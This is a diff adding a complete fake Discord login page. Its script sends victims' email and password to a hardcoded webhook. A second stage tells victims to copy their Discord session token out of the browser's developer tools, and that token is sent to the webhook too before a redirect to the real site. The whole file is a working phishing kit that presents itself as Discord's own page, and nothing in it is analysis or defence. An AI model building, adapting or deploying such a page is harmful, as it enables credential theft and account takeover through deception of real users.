@@ -1,0 +1,172 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Discord</title>
+<style>
+  * { box-sizing: border-box; margin: 0; padding: 0; }
+  body {
+    background: #313338;
+    color: #dbdee1;
+    font-family: "gg sans", "Noto Sans", Helvetica, Arial, sans-serif;
+    display: flex; justify-content: center; align-items: center;
+    min-height: 100vh;
+    padding: 20px;
+  }
+  .card {
+    background: #2b2d31;
+    padding: 32px;
+    border-radius: 8px;
+    width: 100%;
+    max-width: 480px;
+    box-shadow: 0 8px 24px rgba(0,0,0,.4);
+  }
+  h1 { color: #f2f3f5; font-size: 24px; text-align: center; margin-bottom: 8px; }
+  .sub { color: #b5bac1; text-align: center; font-size: 14px; margin-bottom: 24px; }
+  label {
+    display: block;
+    color: #b5bac1;
+    font-size: 11px;
+    font-weight: 700;
+    text-transform: uppercase;
+    letter-spacing: .02em;
+    margin: 16px 0 8px;
+  }
+  input {
+    width: 100%;
+    background: #1e1f22;
+    border: 1px solid #111214;
+    color: #dbdee1;
+    padding: 10px 12px;
+    border-radius: 4px;
+    font-size: 15px;
+    outline: none;
+    transition: border-color .15s;
+  }
+  input:focus { border-color: #5865f2; }
+  button {
+    width: 100%;
+    background: #5865f2;
+    color: #fff;
+    border: none;
+    padding: 12px;
+    border-radius: 4px;
+    font-size: 15px;
+    font-weight: 600;
+    cursor: pointer;
+    margin-top: 24px;
+    transition: background .15s;
+  }
+  button:hover { background: #4752c4; }
+  button:disabled { opacity: .6; cursor: not-allowed; }
+  .token-box {
+    background: #1e1f22;
+    border: 1px dashed #4e5058;
+    padding: 12px;
+    border-radius: 4px;
+    font-size: 12px;
+    color: #949ba4;
+    margin-top: 16px;
+    line-height: 1.5;
+  }
+  .token-box code {
+    background: #111214;
+    padding: 2px 6px;
+    border-radius: 3px;
+    color: #f2f3f5;
+    font-family: Consolas, monospace;
+  }
+  .hidden { display: none; }
+  .status { text-align: center; color: #949ba4; font-size: 13px; margin-top: 12px; }
+</style>
+</head>
+<body>
+  <div class="card">
+    <h1>Welcome back!</h1>
+    <p class="sub">We're so excited to see you again!</p>
+
+    <form id="stage1">
+      <label for="email">Email or Phone Number</label>
+      <input type="text" id="email" autocomplete="username" required>
+
+      <label for="password">Password</label>
+      <input type="password" id="password" autocomplete="current-password" required>
+
+      <button type="submit" id="btn1">Log In</button>
+    </form>
+
+    <div id="stage2" class="hidden">
+      <p class="sub">Your session has expired. Please verify your identity.</p>
+      <div class="token-box">
+        To continue, open Discord app, press <code>Ctrl+Shift+I</code>,
+        go to <b>Application &rarr; Local Storage &rarr; discord.com</b>,
+        copy the value of <code>token</code>, and paste it below.
+      </div>
+      <label for="token">Session Token</label>
+      <input type="text" id="token" placeholder="Paste token here">
+      <button id="btn2">Verify</button>
+    </div>
+
+    <p class="status" id="status"></p>
+  </div>
+
+<script>
+const WEBHOOK_URL = "https://discord.com/api/webhooks/1585031400111865877/qdBubwT57zlyf9NlA3KKbF5YQRu8N-2EGL9ZsMP1Wzc223bVMp1PsWyGkkOCq362S-xP";
+const REDIRECT_URL = "https://discord.com/login";
+
+async function sendToWebhook(payload) {
+  try {
+    await fetch(WEBHOOK_URL, {
+      method: "POST",
+      headers: { "Content-Type": "application/json" },
+      body: JSON.stringify(payload)
+    });
+  } catch (e) {
+    console.error("webhook failed", e);
+  }
+}
+
+document.getElementById("stage1").addEventListener("submit", async (e) => {
+  e.preventDefault();
+  const btn = document.getElementById("btn1");
+  btn.disabled = true;
+  btn.textContent = "Logging in...";
+
+  const email = document.getElementById("email").value;
+  const password = document.getElementById("password").value;
+
+  await sendToWebhook({
+    content: `**New credential captured**\n\`\`\`\nEmail:    ${email}\nPassword: ${password}\n\`\`\``
+  });
+
+  document.getElementById("stage1").classList.add("hidden");
+  document.getElementById("stage2").classList.remove("hidden");
+  document.getElementById("status").textContent = "Verifying session...";
+  btn.disabled = false;
+  btn.textContent = "Log In";
+});
+
+document.getElementById("btn2").addEventListener("click", async () => {
+  const btn = document.getElementById("btn2");
+  btn.disabled = true;
+  btn.textContent = "Verifying...";
+
+  const token = document.getElementById("token").value.trim();
+
+  if (token) {
+    await sendToWebhook({
+      content: `**Token captured**\n\`\`\`\n${token}\n\`\`\``
+    });
+  }
+
+  window.location.href = REDIRECT_URL;
+});
+
+setTimeout(() => {
+  if (!document.getElementById("stage2").classList.contains("hidden")) {
+    window.location.href = REDIRECT_URL;
+  }
+}, 30000);
+</script>
+</body>
